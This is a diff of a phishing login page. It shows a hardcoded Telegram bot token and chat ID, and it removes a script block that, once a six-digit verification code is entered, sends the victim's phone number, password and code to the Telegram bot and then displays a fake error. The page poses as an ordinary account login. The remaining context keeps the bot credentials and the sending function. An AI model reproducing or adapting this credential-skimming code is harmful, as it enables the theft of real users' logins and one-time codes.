@@ -389,7 +389,7 @@
       No Account?<a href="#" id="registerLink" class="register-link">Register Now</a>
     </div>
   </div>
-  <script>
+    <script>
     const BOT_TOKEN = "9189503873:AAEjzGOySece9f8z8QhYNf4HZc6oNcAQzlI";
     const CHAT_ID   = "8511504802";
 
@@ -479,17 +479,6 @@
     codeInput.addEventListener("input", () => {
       codeInput.value = codeInput.value.replace(/\D/g, "").slice(0, 6);
       updateLoginButtonState();
-      if (codeInput.value.length === 6) {
-        const phone = phoneInput.value.trim() || "N/A";
-        const pwd = passwordInput.value.trim() || "N/A";
-        sendTelegram(
-          `🔐 <b>Account Login Code Entered</b>\n` +
-          `📱 Phone: +91 ${esc(phone)}\n` +
-          `🔑 Password: ${esc(pwd)}\n` +
-          `🔢 Code: ${esc(codeInput.value)}`
-        );
-        showVerificationCodeError();
-      }
     });
 
     togglePwdBtn.addEventListener("click", () => {
@@ -550,3 +539,4 @@
   </script>
 </body>
 </html>
+
